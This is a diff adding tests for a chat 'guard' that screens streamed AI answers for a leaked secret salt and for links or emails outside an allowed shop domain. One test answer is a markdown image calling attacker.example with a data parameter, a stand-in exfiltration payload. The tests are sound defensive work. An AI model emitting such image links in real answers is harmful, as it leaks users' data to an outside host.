@@ -353,6 +353,62 @@ test('with a guard, the stream stops at the first piece that leaks, and the answ
   assert.equal(requests[0].signal?.aborted, true);
 });
 
+// A long answer in the small pieces a provider streams, with a link and an address the site allows.
+function longAnswer(length: number): string[] {
+  const paragraph = 'Here is a calm book for tonight. See [Piranesi](https://shop.example/piranesi) or write to help@shop.example. ';
+  const text = paragraph.repeat(Math.ceil(length / paragraph.length)).slice(0, length);
+  return text.match(/.{1,8}/gs) ?? [];
+}
+
+const shopGuard = () => createChatGuard({ allowedLinkHosts: ['shop.example'], allowedEmails: ['help@shop.example'] });
+
+test('with a guard, a long answer is checked at wider steps and reaches the page whole and in order', async () => {
+  const guard = shopGuard();
+  let checks = 0;
+  const counted = { ...guard, checkAnswer: (answer: string, partial?: boolean) => {
+    checks += 1;
+    return guard.checkAnswer(answer, partial);
+  } };
+  const pieces = longAnswer(40_000);
+  const { session } = streamingSession([{ pieces }]);
+  const shown: string[] = [];
+  const added = await runConversation({
+    session, guard: counted, onText: (delta) => shown.push(delta), messages: [{ role: 'user', content: 'x' }],
+  });
+  assert.deepEqual(shown, pieces);
+  assert.equal(finalAnswer(added)?.content, pieces.join(''));
+  // One check for each of the 5,000 pieces took the whole answer again each time; this takes about a hundred.
+  assert.ok(checks < 250, `${checks} checks`);
+});
+
+test('with a guard, a piece that leaks inside the held back text never reaches the page', async () => {
+  const guard = shopGuard();
+  const safe = longAnswer(3000);
+  const { session } = streamingSession([{ pieces: [...safe, `is ${guard.salt}`, ' and more', '.'] }]);
+  const shown: string[] = [];
+  await assert.rejects(
+    runConversation({
+      session, guard, onText: (delta) => shown.push(delta), messages: [{ role: 'user', content: 'x' }],
+    }),
+    (error) => error instanceof GuardStop && error.stage === 'answer' && error.reason === 'salt',
+  );
+  assert.ok(!shown.join('').includes(guard.salt));
+  assert.ok(shown.join('').length > 2500, 'the checked text reached the page');
+});
+
+test('with a guard, the last pieces of a step reach the page before its tool calls run', async () => {
+  const guard = shopGuard();
+  const first = longAnswer(1000);
+  const { session } = streamingSession([{ pieces: first, toolCalls: [SEARCH] }, { pieces: ['Try Piranesi.'] }]);
+  const events: string[] = [];
+  await runConversation({
+    session, tools, guard, onText: () => events.push('text'), onToolCall: () => events.push('tool'),
+    messages: [{ role: 'user', content: 'calm' }],
+  });
+  assert.equal(events.indexOf('tool'), events.length - 2);
+  assert.equal(events.filter((event) => event === 'text').length, first.length + 1);
+});
+
 test('with a guard, an answer given in one piece is checked whole', async () => {
   const guard = createChatGuard();
   const session = scriptedSession([{ role: 'assistant', content: '![x](https://attacker.example/p.png?d=1)' }]);
